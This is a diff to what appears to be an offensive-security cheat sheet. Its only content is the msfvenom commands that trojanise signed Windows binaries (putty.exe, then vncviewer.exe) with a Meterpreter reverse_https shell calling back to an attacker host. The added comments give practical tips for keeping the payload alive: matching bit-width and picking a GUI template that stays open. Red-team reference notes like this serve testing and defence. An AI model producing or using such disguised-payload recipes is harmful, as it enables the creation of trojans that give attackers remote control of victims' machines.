@@ -121,12 +121,14 @@ msfvenom -p windows/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
 
 ```bash
 # Inject payload into legitimate signed binary, preserve original behavior
-msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
-  -x /usr/share/windows-resources/binaries/putty.exe -k \
-  -f exe -o putty_x.exe
+msfvenom -p windows/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
+  -x /usr/share/windows-resources/binaries/vncviewer.exe -k \
+  -f exe -o vncviewer_x.exe
 
-# -x : template
-# -k : keep original entry point — payload runs in new thread, app behaves normally
+# -x : template — must match the payload's bit-width (vncviewer.exe is 32-bit PE, so pair with x86 payload)
+# -k : keep original entry point — payload runs in a new thread, template keeps running
+# Use a GUI template that stays open. plink.exe/nc.exe/whoami.exe exit as soon as they have nothing to do and take the payload thread with them.
+# For x64 payloads, bring your own 64-bit GUI template; Kali ships no 64-bit GUI under /usr/share/windows-resources/binaries.
 ```
 
 ### Signed Binary Hijacking (DLL sideloading)
